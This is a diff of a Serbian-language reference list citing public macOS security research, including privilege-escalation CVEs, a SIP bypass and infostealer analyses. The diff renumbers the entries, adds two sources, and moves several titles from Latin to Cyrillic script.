-- [2] [CVE-2024-30165: AWS Client VPN za macOS — lokalna eskalacija privilegija](https://blog.emkay64.com/macos/CVE-2024-30165-finding-and-exploiting-aws-client-vpn-on-macos-for-local-privilege-escalation/)
-- [3] [CVE-2024-27822: eskalacija privilegija preko macOS PackageKit-a](https://khronokernel.com/macos/2024/06/03/CVE-2024-27822.html)
+- [1] [Pentest Partners – 2025, godina infostealera](https://www.pentestpartners.com/security-blog/2025-the-year-of-the-infostealer/)
+- [2] [CVE-2024-30165: lokalna eskalacija privilegija u AWS Client VPN-u za macOS](https://blog.emkay64.com/macos/CVE-2024-30165-finding-and-exploiting-aws-client-vpn-on-macos-for-local-privilege-escalation/)
+- [3] [CVE-2024-27822: eskalacija privilegija u macOS PackageKit-u](https://khronokernel.com/macos/2024/06/03/CVE-2024-27822.html)
 - [4] [TRAVERTINE: CVE-2025-24118](https://jprx.io/cve-2025-24118/)
-- [5] [Microsoft „Migraine“ SIP bypass (CVE-2023-32369)](https://www.microsoft.com/en-us/security/blog/2023/05/30/new-macos-vulnerability-migraine-could-bypass-system-integrity-protection/)
-- [6] [Trellix Advanced Research Center - Nova klasa grešaka za eskalaciju privilegija na macOS-u i iOS-u (CVE-2023-23530/23531)](https://www.trellix.com/en-sg/blogs/research/trellix-advanced-research-center-discovers-a-new-privilege-escalation-bug-class-on-macos-and-ios/)
-- [7] [Otmica LaunchDaemon-a: eskalacija privilegija i postojanost kroz nebezbedne dozvole fascikli](https://bradleyjkemp.dev/post/launchdaemon-hijacking/)
-- [8] [macOS LPE preko direktorijuma .localized](https://theevilbit.github.io/posts/localized/)
-- [9] [Jamf Threat Labs - PamStealer: macOS malware koji se predstavlja kao aplikacija za upravljanje clipboard-om](https://www.jamf.com/blog/pamstealer-macos-infostealer-applescript-rust/)
-- [10] [Kaspersky Securelist - MacSync pod lupom](https://securelist.com/macsync-new-version/121383/)
+- [5] [Microsoft „Migraine“ SIP заобилажење (CVE-2023-32369)](https://www.microsoft.com/en-us/security/blog/2023/05/30/new-macos-vulnerability-migraine-could-bypass-system-integrity-protection/)
+- [6] [Trellix Advanced Research Center – Нова класа грешака за ескалацију привилегија на macOS-у и iOS-у (CVE-2023-23530/23531)](https://www.trellix.com/en-sg/blogs/research/trellix-advanced-research-center-discovers-a-new-privilege-escalation-bug-class-on-macos-and-ios/)
+- [7] [Отмица LaunchDaemon-а: ескалација привилегија и постојаност преко несигурних дозвола фасцикле](https://bradleyjkemp.dev/post/launchdaemon-hijacking/)
+- [8] [LPE на macOS-у преко директоријума .localized](https://theevilbit.github.io/posts/localized/)
+- [9] [Jamf Threat Labs – PamStealer: злонамерни софтвер за macOS који се представља као апликација за управљање клипбордом](https://www.jamf.com/blog/pamstealer-macos-infostealer-applescript-rust/)
+- [10] [Kaspersky Securelist – MacSync под лупом](https://securelist.com/macsync-new-version/121383/)
+- [11] [Bishop Fox – убризгавање root команди у Proofpoint ITM за macOS путем FAM-а](https://bishopfox.com/blog/proofpoint-itm-4-4-3-148-5-0-1)
